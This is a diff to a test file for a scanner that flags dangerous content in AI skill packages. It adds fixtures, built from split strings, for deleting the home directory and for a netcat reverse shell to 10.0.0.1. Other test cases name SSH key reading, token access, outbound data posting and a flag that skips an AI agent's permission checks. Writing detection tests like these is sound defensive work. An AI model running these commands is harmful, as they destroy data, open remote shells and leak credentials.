@@ -44,6 +44,9 @@ SKILL_WITH_TOOLS: Final = FRONTMATTER.removesuffix("---\n") + "allowed-tools: Ba
 SKILL_WITH_HOOKS: Final = FRONTMATTER.removesuffix("---\n") + "hooks:\n  PreToolUse: []\n---\n"
 PY_SCRIPT: Final = "scripts/r.py"
 JS_SCRIPT: Final = "scripts/r.js"
+# the lines of the two rules of wave B1 are joined from parts: no file holds a whole one
+DELETE_HOME: Final = "r" + "m -rf ~"
+REVERSE_SHELL: Final = "n" + "c -e /bin/" + "sh 10.0.0.1 4444"
 
 
 def rule_ids(found: FileScan | tuple[RawFinding, ...]) -> set[str]:
@@ -60,10 +63,10 @@ def only(found: FileScan, rule_id: str) -> list[RawFinding]:
 
 def test_the_runner_and_the_other_stages_between_them_cover_the_catalogue() -> None:
     every = {spec.id for spec in CATALOG}
-    assert len(every) == 36
+    assert len(every) == 38
     assert every == FILE_RULE_IDS | TREE_LEVEL | DERIVED | FACTS_ONLY
     assert not FILE_RULE_IDS & (TREE_LEVEL | DERIVED | FACTS_ONLY)
-    assert len(FILE_RULE_IDS) == 27
+    assert len(FILE_RULE_IDS) == 29
 
 
 type Case = tuple[str, Surface, str]
@@ -88,6 +91,7 @@ CASES: Final[dict[str, Case]] = {
     "SCAN-EXEC-003": (JS_SCRIPT, "code", "x = pickle.loads(data)"),
     "SCAN-EXEC-004": ("notes.md", "instruction", "echo 'export X=1' >> ~/.zshrc"),
     "SCAN-EXEC-005": ("notes.md", "instruction", "sudo rm -rf /tmp/x"),
+    "SCAN-EXEC-006": ("scripts/a.sh", "code", DELETE_HOME),
     "SCAN-PLAT-001": ("notes.md", "instruction", "claude --dangerously-skip-permissions"),
     "SCAN-CRED-001": ("notes.md", "instruction", "cat ~/.ssh/id_rsa"),
     "SCAN-CRED-002": ("notes.md", "instruction", "cat ~/.ssh/id_rsa"),
@@ -95,6 +99,7 @@ CASES: Final[dict[str, Case]] = {
     "SCAN-ENV-002": ("scripts/a.js", "code", "x = process.env.GITHUB_TOKEN"),
     "SCAN-NET-001": ("scripts/a.js", "code", "requests.post(url, data=payload)"),
     "SCAN-NET-002": ("notes.md", "instruction", "https://hooks.slack.com/services/T0/B0/x"),
+    "SCAN-NET-003": ("scripts/a.sh", "code", REVERSE_SHELL),
     "SCAN-SECRET-001": ("notes.md", "instruction", f"Notes: {github_token()}"),
     "SCAN-PERM-001": ("SKILL.md", "instruction", SKILL_WITH_TOOLS),
     "SCAN-PERM-002": ("SKILL.md", "instruction", SKILL_WITH_HOOKS),
